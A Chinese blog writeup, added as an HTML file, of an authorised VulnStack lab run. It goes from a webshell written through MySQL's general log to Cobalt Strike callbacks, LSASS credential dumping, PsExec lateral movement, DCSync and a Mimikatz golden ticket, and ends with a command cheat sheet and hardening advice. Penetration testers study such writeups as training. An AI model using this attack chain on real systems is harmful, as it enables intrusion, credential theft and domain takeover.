@@ -1,0 +1,590 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>红日 1（VulnStack）二刷全流程 Writeup - gz2008的技术博客</title>
+  <style>
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      padding: 40px 20px;
+      color: #1e293b;
+      background: #f6f9fc;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", sans-serif;
+      line-height: 1.8;
+    }
+    .container {
+      max-width: 920px;
+      margin: auto;
+      padding: 40px;
+      background: #fff;
+      border-radius: 8px;
+      box-shadow: 0 10px 30px rgba(0, 0, 0, .05);
+    }
+    .back-link { color: #2563eb; text-decoration: none; }
+    h1 {
+      margin: 20px 0;
+      padding-bottom: 15px;
+      border-bottom: 2px solid #eef2f6;
+      color: #0f172a;
+      font-size: 2rem;
+      line-height: 1.35;
+    }
+    h2 {
+      margin-top: 38px;
+      padding-left: 10px;
+      border-left: 4px solid #3b82f6;
+      font-size: 1.45rem;
+    }
+    h3 { margin-top: 28px; color: #1d4ed8; font-size: 1.12rem; }
+    p, li { color: #475569; }
+    code {
+      padding: 2px 5px;
+      border-radius: 4px;
+      background: #f1f5f9;
+      color: #be123c;
+      overflow-wrap: anywhere;
+    }
+    pre {
+      padding: 15px;
+      border-radius: 6px;
+      background: #1e293b;
+      color: #e2e8f0;
+      overflow-x: auto;
+    }
+    pre code { padding: 0; background: none; color: inherit; }
+    table {
+      width: 100%;
+      margin: 18px 0;
+      border-collapse: collapse;
+      font-size: .94rem;
+    }
+    th, td {
+      padding: 10px 12px;
+      border: 1px solid #e2e8f0;
+      text-align: left;
+      vertical-align: top;
+    }
+    th { background: #eff6ff; color: #1e3a8a; }
+    blockquote {
+      margin: 18px 0;
+      padding: 12px 16px;
+      border-left: 4px solid #f97316;
+      background: #fff7ed;
+      color: #9a3412;
+    }
+    blockquote p { margin: 0; color: inherit; }
+    figure { margin: 24px 0; }
+    figure img {
+      display: block;
+      width: 100%;
+      height: auto;
+      border: 1px solid #dbe3ee;
+      border-radius: 8px;
+    }
+    figcaption { margin-top: 8px; color: #64748b; font-size: .9rem; }
+    @media (max-width: 600px) {
+      body { padding: 0; }
+      .container { padding: 24px 18px; }
+      h1 { font-size: 1.65rem; }
+      table { display: block; overflow-x: auto; }
+    }
+  </style>
+</head>
+<body>
+<main class="container">
+  <a class="back-link" href="index.html">← 返回红日靶场首页</a>
+<h1>红日 1（VulnStack）二刷全流程 Writeup</h1>
+<h2>Overview</h2>
+<ul>
+<li>类型：Web 打点 / 内网横向 / 域控接管</li>
+<li>靶场：VulnStack 红日 1</li>
+<li>日期：2026-12-14 至 2026-12-17</li>
+<li>起点：公网可达的 Windows 7 Web 服务</li>
+<li>终点：获取域内 <code>krbtgt</code> 凭据材料，伪造并注入黄金票据，成功访问域控 <code>C$</code> 管理共享</li>
+<li>结果：通关</li>
+</ul>
+<blockquote>
+<p>本文只记录本地授权靶场。明文口令、NTLM 哈希、AES 密钥、会话 token 等敏感内容均已移除或从截图中裁剪、遮盖。</p>
+</blockquote>
+<h3>关于“二刷”的环境差异</h3>
+<p>这次靶机复用了上一轮已经完成过提权的环境，因此部分系统状态与全新镜像不同。执行 <code>whoami /all</code> 时，Web 访问所用的身份已经显示为 <code>GOD\Administrator</code>，并且位于 <code>Domain Admins</code>、<code>Enterprise Admins</code>、<code>Schema Admins</code> 等组中。</p>
+<p>这一状态只用于说明本次实际起点。本文不会把上一轮已经完成的本地提权误写成这一轮再次完成的攻击步骤。另一方面，新上线的 Cobalt Strike Beacon 仍以 <code>Administrator*</code> 身份运行，所以后面依然单独执行了 <code>svc-exe</code> 提权，得到了新的 <code>SYSTEM*</code> 子会话。</p>
+<hr/>
+<h2>1. 环境与拓扑</h2>
+<pre><code class="language-text">攻击机（Windows）
+  ├─ 192.168.111.1    VMnet1
+  └─ WSL              Cobalt Strike TeamServer
+
+STU1（Windows 7 SP1 x86）
+  ├─ 外网卡：192.168.111.128
+  └─ 内网卡：192.168.52.143
+
+OWA（Windows Server 2008 R2，域控）
+  └─ 192.168.52.138
+
+2003（Windows Server 2003，域外机器）
+  └─ 192.168.52.141
+
+域：god.org（GOD）
+域 SID：S-1-5-21-2952760202-1353902439-2381784089</code></pre>
+<table>
+<thead>
+<tr>
+<th>主机</th>
+<th>网段</th>
+<th>角色</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>192.168.111.1</code></td>
+<td>VMnet1</td>
+<td>Windows 攻击机与外网跳板地址</td>
+</tr>
+<tr>
+<td><code>192.168.111.128</code></td>
+<td>VMnet1</td>
+<td>STU1 公网入口</td>
+</tr>
+<tr>
+<td><code>192.168.52.143</code></td>
+<td>内网 <code>/24</code></td>
+<td>STU1 内网地址，后续横向跳板</td>
+</tr>
+<tr>
+<td><code>192.168.52.138</code></td>
+<td>内网 <code>/24</code></td>
+<td>域控 OWA</td>
+</tr>
+<tr>
+<td><code>192.168.52.141</code></td>
+<td>内网 <code>/24</code></td>
+<td>独立 Server 2003，<code>WORKGROUP</code></td>
+</tr>
+</tbody></table>
+<p>实验时 Cobalt Strike TeamServer 运行在 WSL 中。为了让靶机能回连，攻击机侧把 TCP <code>8443</code> 转发到 WSL 的本地监听地址；后续内网横向则使用 STU1 的 <code>192.168.52.143:4444</code> 作为回连入口。</p>
+<hr/>
+<h2>2. 外网信息收集</h2>
+<h3>2.1 端口与服务</h3>
+<p>首先对公网入口进行扫描：</p>
+<pre><code class="language-bash">nmap -T4 -A -v 192.168.111.128</code></pre>
+<p>主要结果：</p>
+<pre><code class="language-text">PORT     STATE SERVICE            VERSION
+80/tcp   open  http               Apache httpd 2.4.23 ((Win32) OpenSSL/1.0.2j PHP/5.4.45)
+3306/tcp open  mysql              MySQL (unauthorized)
+3389/tcp open  ssl/ms-wbt-server</code></pre>
+<figure><img alt="Nmap 扫描结果" src="assets/redsun1-second-run/01-nmap.png"/><figcaption>Nmap 扫描结果</figcaption></figure>
+<p>80、3306、3389 都开放时，Web 是最先可以继续枚举的入口；MySQL 和 RDP 暂时缺少凭据。</p>
+<h3>2.2 探针页泄露的环境信息</h3>
+<p>目录爆破和后续访问发现了 phpStudy 2014 探针页，泄露内容包括：</p>
+<pre><code class="language-text">系统：Windows NT STU1 6.1 build 7601
+架构：i586（32 位）
+Web：Apache 2.4.23 (Win32) + PHP 5.4.45
+绝对路径：C:/phpStudy/WWW
+探针路径：C:/phpStudy/WWW/l.php
+short_open_tag：Off
+display_errors：On
+upload_max_filesize：2M
+post_max_size：8M
+max_execution_time：30 秒</code></pre>
+<figure><img alt="phpStudy 探针页" src="assets/redsun1-second-run/02-phpstudy-probe.png"/><figcaption>phpStudy 探针页</figcaption></figure>
+<p>这些信息直接决定了后面的选择：</p>
+<ul>
+<li><code>C:/phpStudy/WWW</code> 是确定可用的 Web 根目录。</li>
+<li>i586 表示目标为 32 位，C2 应生成 x86 payload。</li>
+<li><code>short_open_tag=Off</code>，WebShell 必须使用完整的 <code>&lt;?php ... ?&gt;</code>。</li>
+<li><code>display_errors=On</code>，SQL 或 PHP 报错会直接反馈，便于排查。</li>
+</ul>
+<h3>2.3 目录爆破</h3>
+<p>使用 feroxbuster 对站点进行枚举，命中 <code>/PhpMyAdmin/</code>、<code>/l.php</code>、<code>/phpinfo.php</code> 等入口：</p>
+<figure><img alt="feroxbuster 命中结果" src="assets/redsun1-second-run/03-feroxbuster-results.png"/><figcaption>feroxbuster 命中结果</figcaption></figure>
+<p>其中 <code>/phpinfo.php</code> 返回约 70 KB，<code>/PhpMyAdmin/</code> 返回 phpMyAdmin 登录页。</p>
+<figure><img alt="phpMyAdmin 登录页" src="assets/redsun1-second-run/04-phpmyadmin-login.png"/><figcaption>phpMyAdmin 登录页</figcaption></figure>
+<p>phpStudy 2014 的 MySQL <code>root</code> 使用了安装后的默认弱口令。输入该默认口令后成功进入 phpMyAdmin：</p>
+<figure><img alt="phpMyAdmin 登录成功" src="assets/redsun1-second-run/05-phpmyadmin-dashboard.png"/><figcaption>phpMyAdmin 登录成功</figcaption></figure>
+<p>因此获得的是 MySQL 最高数据库权限。下一步要判断：数据库能否把可控内容写入 Web 目录，进而转换成 PHP 代码执行。</p>
+<hr/>
+<h2>3. 从数据库写文件到 WebShell</h2>
+<h3>3.1 先验证 <code>INTO OUTFILE</code> 路线</h3>
+<p>在 phpMyAdmin 的 SQL 页面执行：</p>
+<pre><code class="language-sql">SHOW VARIABLES LIKE 'secure_file_priv';</code></pre>
+<figure><img alt="secure_file_priv 为 NULL" src="assets/redsun1-second-run/06-secure-file-priv-null.png"/><figcaption>secure_file_priv 为 NULL</figcaption></figure>
+<p>返回值为 <code>NULL</code>，表示禁用 <code>SELECT ... INTO OUTFILE</code> 和 <code>LOAD_FILE()</code> 这类文件导入导出能力。直接把查询结果写成 WebShell 的常规路线在这里被截断。</p>
+<h3>3.2 改用 MySQL 通用查询日志</h3>
+<p>MySQL 的 <code>general_log</code> 会把执行过的 SQL 记录到指定文件。如果数据库进程对目标路径有写权限，并且日志路径可以被修改到 Web 根目录，就能把查询文本写进 <code>.php</code> 文件。</p>
+<p>打开通用日志：</p>
+<pre><code class="language-sql">SET GLOBAL general_log = 'ON';</code></pre>
+<figure><img alt="开启 MySQL general_log" src="assets/redsun1-second-run/07-general-log-on.png"/><figcaption>开启 MySQL general_log</figcaption></figure>
+<p>把日志文件指向 Web 目录：</p>
+<pre><code class="language-sql">SET GLOBAL general_log_file = 'C:/phpStudy/WWW/x.php';</code></pre>
+<figure><img alt="修改 general_log_file" src="assets/redsun1-second-run/08-general-log-file.png"/><figcaption>修改 general_log_file</figcaption></figure>
+<p>使用以下查询确认配置已经生效：</p>
+<pre><code class="language-sql">SHOW VARIABLES LIKE '%general%';</code></pre>
+<figure><img alt="验证 general_log 配置" src="assets/redsun1-second-run/09-general-log-verify.png"/><figcaption>验证 general_log 配置</figcaption></figure>
+<p>通过一条 <code>SELECT</code> 把 PHP 代码写进日志：</p>
+<pre><code class="language-sql">SELECT '&lt;?php @eval($_POST["c"]);?&gt;';</code></pre>
+<figure><img alt="通过 SELECT 写入 WebShell 内容" src="assets/redsun1-second-run/10-log-webshell-query.png"/><figcaption>通过 SELECT 写入 WebShell 内容</figcaption></figure>
+<p>写入后立即关闭日志，避免继续产生大量垃圾记录：</p>
+<pre><code class="language-sql">SET GLOBAL general_log = 'OFF';</code></pre>
+<p>由于 <code>short_open_tag=Off</code>，这里必须使用 <code>&lt;?php</code> 开头。日志文件里还会包含 MySQL 启动信息和查询记录等前置文本；PHP 遇到可执行片段后仍会执行，但直接返回命令结果时可能带有日志噪声。</p>
+<h3>3.3 验证 WebShell</h3>
+<p>访问：</p>
+<pre><code class="language-text">http://192.168.111.128/x.php</code></pre>
+<p>页面直接输出了 MySQL 通用日志，其中包括设置日志路径、查询变量和关闭日志等记录，证明查询内容确实被写入了 Web 可访问的 PHP 文件：</p>
+<figure><img alt="访问日志生成的 WebShell" src="assets/redsun1-second-run/11-webshell-access.png"/><figcaption>访问日志生成的 WebShell</figcaption></figure>
+<p>至此，数据库写权限成功转换成了 Web 代码执行。</p>
+<hr/>
+<h2>4. 立足与 C2 上线</h2>
+<h3>4.1 AntSword 连接与二刷身份</h3>
+<p>使用 AntSword 连接 <code>http://192.168.111.128/x.php</code> 后，可以在虚拟终端中执行系统命令。由于这次是二刷，执行：</p>
+<pre><code class="language-cmd">whoami /all</code></pre>
+<p>得到的用户名已经是 <code>god\administrator</code>，并包含：</p>
+<pre><code class="language-text">GOD\Domain Admins
+GOD\Enterprise Admins
+GOD\Schema Admins</code></pre>
+<figure><img alt="二刷环境下 whoami /all 显示域管理员组" src="assets/redsun1-second-run/12-ant-sword-whoami-all.png"/><figcaption>二刷环境下 whoami /all 显示域管理员组</figcaption></figure>
+<p>这是上一轮已经改变过靶机状态的结果，并不是本次从普通用户重新完成了一次本地内核提权。</p>
+<h3>4.2 创建 HTTP Listener</h3>
+<p>在 Cobalt Strike 中新建 HTTP Listener：</p>
+<pre><code class="language-text">名称：redsun
+Payload：Beacon HTTP
+HTTP 地址：192.168.111.1
+HTTP 端口：8443</code></pre>
+<figure><img alt="Cobalt Strike HTTP Listener" src="assets/redsun1-second-run/13-cs-http-listener.png"/><figcaption>Cobalt Strike HTTP Listener</figcaption></figure>
+<p><code>192.168.111.1</code> 是靶机可达的攻击机地址；如果填写 WSL 内部地址或 <code>127.0.0.1</code>，STU1 无法回连。</p>
+<h3>4.3 生成并上线 x86 Beacon</h3>
+<p>目标系统是 32 位 Windows 7，因此生成 Windows x86 可执行 Beacon，上传到 <code>C:\phpStudy\WWW\</code> 并启动。Cobalt Strike 的 Beacon 列表中出现了 STU1：</p>
+<figure><img alt="STU1 初始 Beacon 上线" src="assets/redsun1-second-run/14-cs-initial-beacon.png"/><figcaption>STU1 初始 Beacon 上线</figcaption></figure>
+<p>可以看到浏览器进程名为 <code>redsun1_x86.exe</code>，用户为 <code>Administrator*</code>，架构为 <code>x86</code>。</p>
+<p>表中 <code>169.254.129.186</code> 是 Npcap Loopback Adapter 导致的自动配置地址，并不是 STU1 真正的内网地址；后续 <code>ipconfig</code> 输出进一步确认内网地址为 <code>192.168.52.143</code>。</p>
+<h3>4.4 <code>svc-exe</code> 提升到 SYSTEM</h3>
+<p>当前 Beacon 是 <code>Administrator*</code>。读取 <code>lsass.exe</code> 内存需要高完整性令牌和 <code>SeDebugPrivilege</code>，所以继续通过 <code>svc-exe</code> 创建服务，以 <code>LocalSystem</code> 启动新的子 Beacon：</p>
+<figure><img alt="通过 svc-exe 提权" src="assets/redsun1-second-run/16-svc-exe-dialog.png"/><figcaption>通过 svc-exe 提权</figcaption></figure>
+<p>随后 Beacon 列表新增了 <code>SYSTEM *</code>、<code>rundll32.exe</code> 的子会话：</p>
+<figure><img alt="新增 SYSTEM 子 Beacon" src="assets/redsun1-second-run/17-system-beacon.png"/><figcaption>新增 SYSTEM 子 Beacon</figcaption></figure>
+<hr/>
+<h2>5. 内网侦察</h2>
+<h3>5.1 确认内网网卡与掩码</h3>
+<p>在 STU1 的 Beacon 中执行：</p>
+<pre><code class="language-cmd">ipconfig</code></pre>
+<figure><img alt="STU1 的 ipconfig" src="assets/redsun1-second-run/15-stu1-ipconfig.png"/><figcaption>STU1 的 ipconfig</figcaption></figure>
+<p>关键信息：</p>
+<pre><code class="language-text">IPv4 地址：192.168.52.143
+子网掩码：255.255.255.0
+默认网关：192.168.52.2</code></pre>
+<p>因此内网网段为 <code>192.168.52.0/24</code>。</p>
+<h3>5.2 扫描内网主机</h3>
+<pre><code class="language-text">portscan 192.168.52.0/24 445,3389,1433,80,22,135,139,88,389,53</code></pre>
+<p>扫描结果：</p>
+<table>
+<thead>
+<tr>
+<th>主机</th>
+<th>关键端口</th>
+<th>SMB 指纹</th>
+<th>判断</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>192.168.52.138</code></td>
+<td>53、88、389、445、3389、80、135、139</td>
+<td><code>OWA</code> / <code>GOD</code></td>
+<td>域控，同时提供 Kerberos、LDAP、DNS</td>
+</tr>
+<tr>
+<td><code>192.168.52.141</code></td>
+<td>445、139、135、80</td>
+<td><code>ROOT-TVI862UBEH</code> / <code>WORKGROUP</code></td>
+<td>域外 Server 2003，不作为域内跳板</td>
+</tr>
+<tr>
+<td><code>192.168.52.143</code></td>
+<td>445、3389、135、139、80</td>
+<td><code>STU1</code> / <code>GOD</code></td>
+<td>当前已控制的跳板机</td>
+</tr>
+</tbody></table>
+<p>这里的核心判断依据是端口组合与 SMB 返回的域字段：<code>.138</code> 同时开放 <code>88 + 389 + 53 + 445</code>，且属于 <code>GOD</code>，可以确定是域控。</p>
+<hr/>
+<h2>6. 读取 LSASS 凭据</h2>
+<p>在 STU1 的 <code>SYSTEM</code> Beacon 中执行：</p>
+<pre><code class="language-text">logonpasswords</code></pre>
+<p>该操作从 <code>lsass.exe</code> 内存中提取登录会话凭据，成功得到：</p>
+<pre><code class="language-text">User Name   : Administrator
+Domain      : GOD
+Logon Server: OWA</code></pre>
+<p>并获得了域管理员的明文口令和 NTLM 凭据材料。原始值不进入发布稿。</p>
+<p>同时在 OWA 上还能看到一个服务会话的机器账号：</p>
+<figure><img alt="OWA$ 机器账号身份" src="assets/redsun1-second-run/20-owa-machine-account.png"/><figcaption>OWA$ 机器账号身份</figcaption></figure>
+<p>该机器账号的 NTLM 哈希同样属于敏感凭据，本文不保留。它具备伪造针对该机器服务的白银票据的理论条件，但本轮实际使用的是后面的 <code>krbtgt</code> 黄金票据，并未继续制作白银票据。</p>
+<hr/>
+<h2>7. 横向移动到域控 OWA</h2>
+<h3>7.1 建立内网回连通道</h3>
+<p>OWA 位于 <code>192.168.52.0/24</code>，无法直接访问攻击机的 <code>192.168.111.1</code>。因此把已经拿到 <code>SYSTEM</code> 的 STU1 作为跳板，在 STU1 内网地址上建立 TCP Beacon 监听：</p>
+<pre><code class="language-text">Listener：redsun
+Payload：windows/beacon_reverse_tcp
+监听地址：192.168.52.143
+监听端口：4444
+代理会话：STU1 的 SYSTEM Beacon</code></pre>
+<figure><img alt="STU1 上的 TCP 转发监听器" src="assets/redsun1-second-run/18-reverse-tcp-listener.png"/><figcaption>STU1 上的 TCP 转发监听器</figcaption></figure>
+<p>Cobalt Strike 操作日志中也记录了对 <code>4444</code> 端口的监听与 TCP Beacon 接收。</p>
+<h3>7.2 为什么需要 <code>make_token</code></h3>
+<p>当前本地进程是 <code>nt authority\system</code>，但 Windows 用 SYSTEM 访问远程 SMB 时，网络身份会表现为计算机账号 <code>GOD\STU1$</code>。STU1$ 只是普通域成员，不能使用域管理员权限写入域控的管理共享和创建服务。</p>
+<p>因此先用已获取的域管理员凭据创建 <code>netonly</code> 登录令牌：</p>
+<pre><code class="language-text">make_token GOD\Administrator &lt;DOMAIN_ADMIN_PASSWORD&gt;</code></pre>
+<p>成功输出：</p>
+<pre><code class="language-text">[+] Impersonated GOD\Administrator (netonly)</code></pre>
+<p><code>netonly</code> 的作用是：本地进程仍是原来的 SYSTEM，但访问远程 SMB、SCM 等网络资源时使用 <code>GOD\Administrator</code> 身份。</p>
+<h3>7.3 使用 PsExec 横向</h3>
+<pre><code class="language-text">jump psexec 192.168.52.138 redsun</code></pre>
+<p>这里的 <code>redsun</code> 是 Listener 名称，不是凭据参数。实际过程是：</p>
+<ol>
+<li>使用 <code>GOD\Administrator</code> 身份连接域控 SMB 445。</li>
+<li>把反向 TCP Beacon 写入 <code>\\192.168.52.138\ADMIN$\9260390.exe</code>。</li>
+<li>通过服务控制管理器创建服务 <code>9260390</code>。</li>
+<li>服务以 <code>LocalSystem</code> 启动该程序。</li>
+<li>域控 Beacon 回连到 <code>192.168.52.143:4444</code>。</li>
+<li>STU1 的 Beacon 把连接转发回 Cobalt Strike TeamServer。</li>
+</ol>
+<p>成功后 Beacon 列表出现 OWA：</p>
+<figure><img alt="OWA 以 SYSTEM 身份上线" src="assets/redsun1-second-run/19-owa-beacon-online.png"/><figcaption>OWA 以 SYSTEM 身份上线</figcaption></figure>
+<p>此时攻击者已经同时控制：</p>
+<ul>
+<li>STU1：外网入口和进入内网的跳板。</li>
+<li>OWA：<code>GOD</code> 域控，当前 Beacon 权限为 <code>SYSTEM</code>。</li>
+</ul>
+<hr/>
+<h2>8. DCSync 获取 <code>krbtgt</code></h2>
+<p>AD 域控之间通过目录复制协议同步账号和密码数据。拥有复制权限的域管理员可以请求其他域控提供指定账号的复制数据，这就是 DCSync。</p>
+<p>在 OWA 的 Beacon 中执行：</p>
+<pre><code class="language-text">dcsync god.org GOD\krbtgt</code></pre>
+<p>参数中的域名必须使用 FQDN <code>god.org</code>，只写 NetBIOS 名 <code>GOD</code> 会报 FQDN 错误。</p>
+<p>从返回数据中确认目标账号为 <code>krbtgt</code>，RID 为 <code>502</code>，所属域 SID：</p>
+<pre><code class="language-text">S-1-5-21-2952760202-1353902439-2381784089</code></pre>
+<p>同时获得了 <code>krbtgt</code> 的 NTLM 与 Kerberos 密钥材料。具体哈希和 AES 密钥均属于敏感凭据，发布稿中以占位符表示：</p>
+<pre><code class="language-text">SAM Username : krbtgt
+Object RID   : 502
+Credentials  : &lt;KRBTGT_NTLM_AND_KERBEROS_KEYS_REDACTED&gt;</code></pre>
+<hr/>
+<h2>9. 创建黄金票据并验证域控访问</h2>
+<h3>9.1 黄金票据原理</h3>
+<p><code>krbtgt</code> 是 Kerberos 密钥分发中心用于签发 TGT 的核心账号。获取其密钥后，可以离线构造一张由域信任的 TGT：</p>
+<ul>
+<li><code>/user:</code> 指定票据上声称的身份。</li>
+<li><code>/sid:</code> 指定域 SID。</li>
+<li><code>/krbtgt:</code> 提供签名所需密钥。</li>
+<li><code>/ptt</code> 表示直接把票据注入当前会话。</li>
+</ul>
+<h3>9.2 使用 Mimikatz 生成并注入票据</h3>
+<pre><code class="language-text">mimikatz kerberos::golden /user:GOD\Administrator /domain:god.org /sid:S-1-5-21-2952760202-1353902439-2381784089 /krbtgt:&lt;KRBTGT_NTLM_HASH&gt; /endin:480 /renewmax:10080 /ptt</code></pre>
+<p>参数说明：</p>
+<table>
+<thead>
+<tr>
+<th>参数</th>
+<th>作用</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>/user:GOD\Administrator</code></td>
+<td>伪造的域管理员身份</td>
+</tr>
+<tr>
+<td><code>/domain:god.org</code></td>
+<td>域 FQDN</td>
+</tr>
+<tr>
+<td><code>/sid:...</code></td>
+<td>域 SID，不包含用户的 RID</td>
+</tr>
+<tr>
+<td><code>/krbtgt:...</code></td>
+<td><code>krbtgt</code> 的 NTLM 哈希</td>
+</tr>
+<tr>
+<td><code>/endin:480</code></td>
+<td>票据初始有效期 480 分钟</td>
+</tr>
+<tr>
+<td><code>/renewmax:10080</code></td>
+<td>最长续期时间 10080 分钟</td>
+</tr>
+<tr>
+<td><code>/ptt</code></td>
+<td>直接 Pass The Ticket 到当前会话</td>
+</tr>
+</tbody></table>
+<p>成功输出中可以看到：</p>
+<pre><code class="language-text">User      : GOD\Administrator
+Domain    : god.org (GOD)
+User Id   : 500
+Groups Id : *513 512 520 518 519
+ServiceKey: [REDACTED]
+-&gt; Ticket : ** Pass The Ticket **
+Golden ticket for 'GOD\Administrator @ god.org' successfully submitted for current session</code></pre>
+<figure><img alt="黄金票据生成并注入成功" src="assets/redsun1-second-run/21-golden-ticket.png"/><figcaption>黄金票据生成并注入成功</figcaption></figure>
+<h3>9.3 验证票据是否被域控接受</h3>
+<p>票据注入后，从同一会话访问域控的 <code>C$</code> 管理共享：</p>
+<pre><code class="language-text">shell dir \\192.168.52.138\c$</code></pre>
+<p>服务器成功返回 <code>C$</code> 根目录内容，说明后续 SMB/Kerberos 认证接受了刚刚注入的黄金票据：</p>
+<figure><img alt="黄金票据成功访问域控 C$" src="assets/redsun1-second-run/22-golden-ticket-proof.png"/><figcaption>黄金票据成功访问域控 C$</figcaption></figure>
+<p>到这里，通关链路完成。</p>
+<hr/>
+<h2>10. 完整攻击链</h2>
+<pre><code class="language-text">对公网 STU1 做端口与目录枚举
+        ↓
+phpStudy 探针泄露绝对路径、32 位系统、PHP 配置
+        ↓
+phpMyAdmin 使用默认弱口令登录，获得 MySQL root
+        ↓
+secure_file_priv=NULL，改用 general_log 把 PHP 写入 x.php
+        ↓
+AntSword 连接 WebShell，上传并启动 x86 Beacon
+        ↓
+svc-exe 创建 SYSTEM 子 Beacon
+        ↓
+ipconfig + portscan 发现内网 192.168.52.0/24 和域控 OWA
+        ↓
+logonpasswords 从 LSASS 获取域管理员凭据
+        ↓
+STU1 建立 4444/TCP 转发，make_token 后 jump psexec
+        ↓
+OWA 以 SYSTEM 上线
+        ↓
+DCSync 获取 krbtgt 凭据材料
+        ↓
+伪造黄金票据并 /ptt 注入
+        ↓
+dir \\192.168.52.138\c$ 成功，域控访问验证通过</code></pre>
+<hr/>
+<h2>11. 踩坑与关键判断</h2>
+<table>
+<thead>
+<tr>
+<th>问题</th>
+<th>现象</th>
+<th>根因</th>
+<th>处理</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>INTO OUTFILE</code> 不可用</td>
+<td>写入文件失败</td>
+<td><code>secure_file_priv=NULL</code> 禁止导入导出</td>
+<td>改用 <code>general_log</code></td>
+</tr>
+<tr>
+<td>日志前置文本污染输出</td>
+<td>命令返回带 MySQL 启动信息</td>
+<td>通用日志从头记录查询</td>
+<td>可再写一个干净的 <code>y.php</code>，或接受日志噪声</td>
+</tr>
+<tr>
+<td>x86 WebShell 内容不生效</td>
+<td>PHP 代码被原样输出</td>
+<td><code>short_open_tag=Off</code></td>
+<td>使用完整 <code>&lt;?php ... ?&gt;</code></td>
+</tr>
+<tr>
+<td>内网地址看似 <code>169.254.x.x</code></td>
+<td>C2 页面显示异常 IP</td>
+<td>CS 取到了 Npcap Loopback</td>
+<td>以 <code>ipconfig</code> 的 <code>192.168.52.143</code> 为准</td>
+</tr>
+<tr>
+<td><code>psexec</code> 直接当命令失败</td>
+<td><code>Unknown command</code></td>
+<td>CS 中横向命令属于 <code>jump</code></td>
+<td>使用 <code>jump psexec</code></td>
+</tr>
+<tr>
+<td><code>jump</code> 中携带密码失败</td>
+<td>Listener 名解析错误</td>
+<td><code>jump</code> 只接受 Listener 名，不接受凭据</td>
+<td>先 <code>make_token</code>，再 <code>jump</code></td>
+</tr>
+<tr>
+<td>SYSTEM 横向身份不足</td>
+<td>有域管理员口令仍无法远程执行</td>
+<td>SYSTEM 访问 SMB 时降级为机器账号</td>
+<td><code>make_token ... netonly</code></td>
+</tr>
+<tr>
+<td>DCSync 域名报错</td>
+<td>提示不是 FQDN</td>
+<td>使用了 <code>GOD</code></td>
+<td>使用 <code>god.org</code></td>
+</tr>
+<tr>
+<td>二刷状态与原始镜像不同</td>
+<td>Web 会话已是域管理员</td>
+<td>复用了上一轮已提权的靶机</td>
+<td>在文中明确区分，不虚构本轮本地提权</td>
+</tr>
+</tbody></table>
+<hr/>
+<h2>12. 清理与加固建议</h2>
+<h3>12.1 靶场清理</h3>
+<p>实验结束后应检查并清理本轮添加的文件、服务和日志配置：</p>
+<pre><code class="language-cmd">sc delete 9260390
+del C:\Windows\9260390.exe</code></pre>
+<p>删除 STU1 上的 WebShell 和上传的 Beacon，例如：</p>
+<pre><code class="language-cmd">del C:\phpStudy\WWW\x.php</code></pre>
+<p>同时恢复 MySQL 日志：</p>
+<pre><code class="language-sql">SET GLOBAL general_log = 'OFF';</code></pre>
+<blockquote>
+<p>以上是清理建议。原始记录未展示清理后的验证输出，不能据此声称已经完成清除。</p>
+</blockquote>
+<h3>12.2 防御要点</h3>
+<ol>
+<li>phpStudy、MySQL 等实验环境不要暴露到不可信网络，安装后立即修改默认口令。</li>
+<li>数据库业务账号应遵循最小权限，不应允许任意修改全局日志或写入 Web 目录。</li>
+<li>Web 目录应关闭脚本执行与任意文件写入的组合；PHP 环境应禁用不必要的危险函数。</li>
+<li>Windows 主机应实施本地管理员分层，避免高权限域凭据长期停留在普通业务服务器内存中。</li>
+<li>启用 LSA 保护等凭据保护措施，限制在成员服务器上直接使用域管理员账号登录。</li>
+<li>监控异常的 DCSync 复制请求、服务创建、<code>ADMIN$</code> 写入和高权限令牌使用。</li>
+<li>一旦怀疑 <code>krbtgt</code> 密钥泄露，应按微软流程连续重置两次并轮换相关信任材料。</li>
+</ol>
+<hr/>
+<h2>13. 关键命令速查</h2>
+<pre><code class="language-text"># 外网枚举
+nmap -T4 -A -v 192.168.111.128
+feroxbuster -u http://192.168.111.128 -w &lt;wordlist&gt;
+
+# MySQL 日志写 WebShell
+SET GLOBAL general_log = 'ON';
+SET GLOBAL general_log_file = 'C:/phpStudy/WWW/x.php';
+SELECT '&lt;?php @eval($_POST["c"]);?&gt;';
+SET GLOBAL general_log = 'OFF';
+
+# 内网侦察
+shell ipconfig
+portscan 192.168.52.0/24 445,3389,1433,80,22,135,139,88,389,53
+
+# SYSTEM 凭据与会话
+logonpasswords
+
+# 横向到 OWA
+rportfwd 4444 windows/beacon_reverse_tcp
+make_token GOD\Administrator &lt;DOMAIN_ADMIN_PASSWORD&gt;
+jump psexec 192.168.52.138 redsun
+
+# DCSync 与黄金票据
+dcsync god.org GOD\krbtgt
+mimikatz kerberos::golden /user:GOD\Administrator /domain:god.org /sid:&lt;DOMAIN_SID&gt; /krbtgt:&lt;KRBTGT_NTLM_HASH&gt; /endin:480 /renewmax:10080 /ptt
+shell dir \\192.168.52.138\c$</code></pre>
+<hr/>
+<h2>14. 总结</h2>
+<p>这次通关的关键不是单一漏洞，而是连续跨过了四层信任边界：</p>
+<ol>
+<li>MySQL 的日志写能力跨到 PHP 代码执行。</li>
+<li>Web 立足点跨到内网 C2 会话。</li>
+<li>域管理员凭据和 STU1 转发通道跨到域控 <code>SYSTEM</code>。</li>
+<li><code>krbtgt</code> 密钥跨到任意域身份的黄金票据。</li>
+</ol>
+<p>其中最关键的工程细节有三点：<code>secure_file_priv=NULL</code> 时仍要记得检查 <code>general_log</code>；SYSTEM 的远程网络身份需要 <code>make_token</code> 才能切换到域管理员；黄金票据生成后必须用真实服务访问验证，例如读取域控 <code>C$</code>，才能证明票据被目标域控接受。</p>
+
+</main>
+</body>
+</html>
